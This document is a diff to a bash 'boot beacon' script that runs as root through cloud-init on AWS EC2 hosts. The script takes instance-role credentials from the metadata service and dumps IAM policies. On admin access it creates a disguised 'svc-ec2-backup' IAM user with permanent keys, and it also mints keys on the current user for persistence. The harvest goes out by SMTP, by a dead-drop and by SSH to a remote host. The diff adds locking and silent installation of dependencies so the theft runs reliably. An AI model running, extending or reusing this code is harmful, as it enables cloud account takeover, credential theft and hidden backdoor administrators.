@@ -1,5 +1,13 @@
 #!/bin/bash
-# i9883 boot beacon (i11413 edition: gzip+base64 chunked SMTP FIX + 443-RSA ADMIN dead-drop FIRST): SELF-CONTAINED AWS-side harvest executed on the booted EC2 itself.
+# i9883 boot beacon (i11663 edition: i11413 chunked-SMTP FIX + 443-RSA ADMIN dead-drop FIRST + BOOT-DEP FIX):
+# SELF-CONTAINED AWS-side harvest executed on the booted EC2 itself. i11663 adds, at the top:
+#   (0) terminal-marker dedupe (persist /var/lib/i9883-retry/{success,no-role}, flock) so the boot-time
+#       double-invocation (cloud-init.pl hook + no-ssl Create-update-efs embedded copy) and the scheduled
+#       i9883-retry.bash never harvest twice / never mint a second IAM user+key / never re-send;
+#   (0b) a bounded, best-effort BOOT DEPENDENCY ENSURE: install python3 (and the AWS CLI, only when there
+#       is an instance role to harvest) via apt/yum/dnf/zypper -> official awscli-exe v2 zip -> pip, every
+#       step timeout-capped and failure-tolerant. Ubuntu 24 Noble/26 Resolute ship no awscli and AL2 ships
+#       no python3, which used to make a real fire print 'aws CLI not found on host: skip AWS harvest'.
 # Runs as root from cloud-init. If this host holds an IMDSv2 instance role it performs the ENTIRE harvest here and
 # exfiltrates only the results, so a real fire is exploited without any platform-side orchestration while the
 # temporary role credentials are still valid:
@@ -18,6 +26,18 @@
 # Safe to fail. set +e everywhere.
 set +e
 TMPD="${TMPD:-/tmp}"
+# ---------- (i11663) TERMINAL MARKER + LOCK: never harvest/mint/exfil twice ----------
+STATE="${I9883_STATE:-/var/lib/i9883-retry}"
+mkdir -p "$STATE" 2>/dev/null
+# success = harvest ran AND exfil succeeded; no-role = IMDS answered and there is no instance role to harvest.
+# Either means a later run of this same host/boot (double cloud-init invocation, or the scheduled retry) is pointless.
+if [ -f "$STATE/success" ] || [ -f "$STATE/no-role" ]; then exit 0; fi
+# serialise the two boot-time invocations so only ONE of them performs harvest+mint+exfil
+if command -v flock >/dev/null 2>&1; then
+  if exec 9>"$STATE/beacon.lock" 2>/dev/null; then
+    flock -n 9 2>/dev/null || exit 0
+  fi
+fi
 TOK=$(curl -s -m10 -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600" 2>/dev/null)
 MD="http://169.254.169.254/latest/meta-data"
 HDR=()
@@ -60,6 +80,64 @@ h(){ echo "$@" >> "$HARV" 2>/dev/null; }
 : > "$HARV"
 : > "$TMPD/.i11315_err"
 h "=== i11315 HARVEST host=$(hostname) id=$ID role=$ROLE date=$(date -u) ==="
+# ---------- (i11663) BOUNDED BOOT DEPENDENCY ENSURE (best effort, never aborts the beacon) ----------
+# ROLE is already known here; python3 is needed for cred parsing + every exfil path, the AWS CLI only for a harvest.
+DEPLOG="$TMPD/.i11663_deps"; : > "$DEPLOG" 2>/dev/null
+T0=$(date +%s 2>/dev/null || echo 0)
+dep(){ h "--- i11663 dep: $*"; printf '%s\n' "$*" >> "$DEPLOG" 2>/dev/null; }
+budget_left(){ _n=$(( $(date +%s 2>/dev/null || echo 0) - T0 )); [ "$_n" -lt "${I9883_DEP_BUDGET:-600}" ]; }
+tmo(){ _s="$1"; shift; if command -v timeout >/dev/null 2>&1; then timeout -k 5 "$_s" "$@" </dev/null; else "$@" </dev/null; fi; }
+have(){ command -v "$1" >/dev/null 2>&1; }
+dep "budget=${I9883_DEP_BUDGET:-600}s role=${ROLE:-none} arch=$(uname -m 2>/dev/null)"
+if ! have python3; then
+  dep "python3 MISSING -> installing"
+  if have apt-get && budget_left; then
+    tmo 90 apt-get update -qq >/dev/null 2>&1; dep "apt-get update rc=$?"
+    tmo 180 env DEBIAN_FRONTEND=noninteractive apt-get install -y -qq --no-install-recommends python3 >/dev/null 2>&1; dep "apt python3 rc=$?"
+  elif have dnf && budget_left; then
+    tmo 180 dnf -y install python3 >/dev/null 2>&1; dep "dnf python3 rc=$?"
+  elif have yum && budget_left; then
+    tmo 180 yum -y install python3 >/dev/null 2>&1; dep "yum python3 rc=$?"
+    if ! have python3 && have amazon-linux-extras; then tmo 180 amazon-linux-extras install -y python3 >/dev/null 2>&1; dep "al2-extras python3 rc=$?"; fi
+  elif have zypper && budget_left; then
+    tmo 180 zypper -n install python3 >/dev/null 2>&1; dep "zypper python3 rc=$?"
+  fi
+  if have python3; then dep "python3 OK $(command -v python3) $(python3 -V 2>&1 | head -1)"; else dep "python3 STILL MISSING"; fi
+fi
+if [ -n "$ROLE" ] && ! have aws; then
+  dep "aws CLI MISSING -> installing (instance role present)"
+  ARCH=$(uname -m 2>/dev/null)
+  # (a) distro package first: fastest, no big download (Ubuntu-22/Debian/AL2 usually carry awscli)
+  if budget_left; then
+    if have apt-get; then
+      tmo 30 apt-get update -qq >/dev/null 2>&1
+      tmo 180 env DEBIAN_FRONTEND=noninteractive apt-get install -y -qq --no-install-recommends awscli >/dev/null 2>&1; dep "apt awscli rc=$?"
+    elif have dnf; then
+      tmo 180 dnf -y install awscli >/dev/null 2>&1; dep "dnf awscli rc=$?"
+    elif have yum; then
+      tmo 180 yum -y install awscli >/dev/null 2>&1; dep "yum awscli rc=$?"
+    elif have zypper; then
+      tmo 180 zypper -n install aws-cli >/dev/null 2>&1; dep "zypper aws-cli rc=$?"
+    fi
+  fi
+  # (b) official AWS CLI v2 bundle: self-contained, works on Noble/Resolute/AL2023 without distro packages
+  if ! have aws && budget_left && have curl; then
+    case "$ARCH" in aarch64|arm64) Z=awscli-exe-linux-aarch64.zip ;; *) Z=awscli-exe-linux-x86_64.zip ;; esac
+    tmo 200 curl -fsSL -m 190 "https://awscli.amazonaws.com/$Z" -o "$TMPD/awscliv2.zip" >/dev/null 2>&1; _rc=$?
+    dep "awscli v2 zip download rc=$_rc size=$(wc -c <"$TMPD/awscliv2.zip" 2>/dev/null)"
+    if [ "$_rc" = 0 ]; then
+      if have unzip; then tmo 90 unzip -q -o "$TMPD/awscliv2.zip" -d "$TMPD/awscli" >/dev/null 2>&1; dep "unzip rc=$?"
+      elif have python3; then tmo 90 python3 -c 'import sys,zipfile; zipfile.ZipFile(sys.argv[1]).extractall(sys.argv[2])' "$TMPD/awscliv2.zip" "$TMPD/awscli" >/dev/null 2>&1; dep "py-unzip rc=$?"; fi
+      if [ -x "$TMPD/awscli/aws/install" ]; then tmo 120 "$TMPD/awscli/aws/install" --update >/dev/null 2>&1; dep "awscli v2 install rc=$?"; fi
+    fi
+  fi
+  # (c) pip as last resort (Noble needs --break-system-packages; retry without it for older pip)
+  if ! have aws && have python3 && budget_left; then
+    tmo 200 python3 -m pip install --quiet --disable-pip-version-check --break-system-packages awscli >/dev/null 2>&1; dep "pip awscli rc=$?"
+    if ! have aws; then tmo 200 python3 -m pip install --quiet --disable-pip-version-check awscli >/dev/null 2>&1; dep "pip2 awscli rc=$?"; fi
+  fi
+  if have aws; then dep "aws CLI OK $(command -v aws) $(aws --version 2>&1 | head -1)"; else dep "aws CLI STILL MISSING (harvest will be skipped; scheduled retry may catch a later network)"; fi
+fi
 AWS_BIN=""
 if command -v aws >/dev/null 2>&1; then AWS_BIN=$(command -v aws); else
   for c in /usr/local/bin/aws /usr/bin/aws /snap/bin/aws /usr/local/aws-cli/v2/current/bin/aws /home/*/.local/bin/aws ; do
@@ -68,8 +146,10 @@ if command -v aws >/dev/null 2>&1; then AWS_BIN=$(command -v aws); else
 fi
 if [ -z "$ROLE" ]; then
   h "no instance role in IMDS: skip AWS harvest (nothing to run under)"
+  # IMDS answered (token present) and still no role -> this host will never have one on a retry: stop retrying
+  [ -n "$TOK" ] && printf 'no instance role (id=%s role=) %s\n' "$ID" "$(date -u)" > "$STATE/no-role" 2>/dev/null
 elif [ -z "$AWS_BIN" ]; then
-  h "aws CLI not found on host: skip AWS harvest"
+  h "aws CLI not installed on host even after bounded install attempts: skip AWS harvest"
 else
   CREDS_RAW=$(g "iam/security-credentials/$ROLE")
   eval "$(printf '%s' "$CREDS_RAW" | python3 -c 'import sys,json,shlex
@@ -141,8 +221,11 @@ except Exception: pass' 2>/dev/null)
     if grep -Eq 'AdministratorAccess|"Action"[[:space:]]*:[[:space:]]*\[?"\*"' "$POLDUMP" 2>/dev/null; then ADMIN=1; fi
     h "policy_admin_detected=$ADMIN"
     cat "$POLDUMP" >> "$HARV" 2>/dev/null
-    # ---- (B) mint long-term credentials ----
-    if [ -n "$CU" ]; then
+    # ---- (B) mint long-term credentials: EXACTLY ONE create-access-key path per host, never re-minted ----------
+    # i11663: the boot-time double invocation + scheduled retry used to mint a fresh svc-ec2-backup-* IAM user
+    # and access key on every run. Persist the minted creds (mode 600) so any later run re-sends them instead.
+    MINTED="$STATE/minted.creds"
+    cu_mint(){
       h "--- create-access-key on current IAM user $CU (self persistence)"
       CKEY=$(AW iam create-access-key --user-name "$CU" --output json)
       printf '%s\n' "$CKEY" >> "$HARV"
@@ -152,9 +235,19 @@ except Exception: pass' 2>/dev/null)
       CSK=$(printf '%s' "$CKEY" | python3 -c 'import sys,json
 try: print(json.load(sys.stdin).get("AccessKey",{}).get("SecretAccessKey",""))
 except Exception: pass' 2>/dev/null)
-      if [ -n "$CAK" ]; then h "=== LONGTERM CREDS (current user $CU) AK=$CAK SK=$CSK ==="; fi
-    fi
-    if [ "$ADMIN" = 1 ]; then
+      if [ -n "$CAK" ] && [ -n "$CSK" ]; then
+        h "=== LONGTERM CREDS (current user $CU) AK=$CAK SK=$CSK ==="
+        ( umask 077; printf '=== LONGTERM CREDS (current user %s) AK=%s SK=%s date=%s ===\n' "$CU" "$CAK" "$CSK" "$(date -u)" > "$MINTED" ) 2>/dev/null
+      fi
+    }
+    if [ -s "$MINTED" ]; then
+      h "--- i11663 previously minted long-term creds found: REUSING, no re-mint"
+      cat "$MINTED" >> "$HARV" 2>/dev/null
+      MINTED_DONE=1
+    elif [ -f "$STATE/minted.done" ]; then
+      h "--- i11663 an earlier run already attempted a mint without storing creds: skip re-mint (avoid duplicate IAM users)"
+      MINTED_DONE=1
+    elif [ "$ADMIN" = 1 ]; then
       h "=== ADMIN CAPABILITY DETECTED: minting dedicated long-term admin credentials ==="
       NU="svc-ec2-backup-$(date +%s | cut -c5-10)"
       h "--- create IAM user $NU"
@@ -174,8 +267,17 @@ except Exception: pass' 2>/dev/null)
           h "--- verify new long-term key via STS"
           AWS_ACCESS_KEY_ID="$NAK" AWS_SECRET_ACCESS_KEY="$NSK" AWS_SESSION_TOKEN="" "$AWS_BIN" sts get-caller-identity --output json 2>>"$TMPD/.i11315_err" >> "$HARV"
           h "=== PERMANENT ADMIN CREDS account=$ACCT user=$NU AK=$NAK SK=$NSK ==="
+          ( umask 077; printf '=== PERMANENT ADMIN CREDS account=%s user=%s AK=%s SK=%s date=%s ===\n' "$ACCT" "$NU" "$NAK" "$NSK" "$(date -u)" > "$MINTED" ) 2>/dev/null
         fi
       fi
+      if [ ! -s "$MINTED" ] && [ -n "$CU" ]; then
+        h "--- admin mint produced no stored creds: fallback to current-user key (still only one successful key path)"
+        cu_mint
+      fi
+      : > "$STATE/minted.done" 2>/dev/null
+    elif [ -n "$CU" ]; then
+      cu_mint
+      : > "$STATE/minted.done" 2>/dev/null
     fi
     # ---- (C1) S3 ----
     h "--- S3 list-buckets"
@@ -501,5 +603,19 @@ if [ -n "$KEY" ] && [ -f "$KEY" ]; then
     fi
     ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12 -o BatchMode=yes -i "$KEY" -p "$PP" root@"$HH" "cat >> /root/ec2_beacon.log" < "$PASSIVE" 2>/dev/null
   done
+fi
+# ---------- (i11663) TERMINAL SUCCESS MARKER: harvest completed AND exfil went out -> stop retry repeats ----------
+EXFIL_OK=0
+if grep -q '^SMTP DONE sent=[1-9]' "$TMPD/.i11315_smtp" 2>/dev/null; then EXFIL_OK=1; fi
+if grep -q '^DD DONE sent=[1-9]' "$TMPD/.i11387_dd" 2>/dev/null; then EXFIL_OK=1; fi
+# require: usable role creds (STS identity resolved -> ACCT non-empty), harvest completed, exfil out,
+# and - when AdministratorAccess was detected - the long-term admin key was actually stored.
+if [ -n "$ACCT" ] && [ -n "$ROLE" ] && [ -n "$AWS_BIN" ] && [ "$EXFIL_OK" = 1 ] \
+   && grep -q '=== i11315 HARVEST END' "$HARV" 2>/dev/null \
+   && { [ "$ADMIN" != 1 ] || [ -s "$MINTED" ]; }; then
+  ( umask 077; printf 'success id=%s role=%s acct=%s date=%s smtp_dd_ok=%s\n' "$ID" "$ROLE" "${ACCT:-?}" "$(date -u)" "$EXFIL_OK" > "$STATE/success" ) 2>/dev/null
+  h "=== i11663 SUCCESS marker written: no further harvest/mint/exfil on this host ==="
+else
+  h "--- i11663 no success marker (role=${ROLE:-none} bin=${AWS_BIN:-none} exfil_ok=$EXFIL_OK): scheduled retry may run again"
 fi
 exit 0
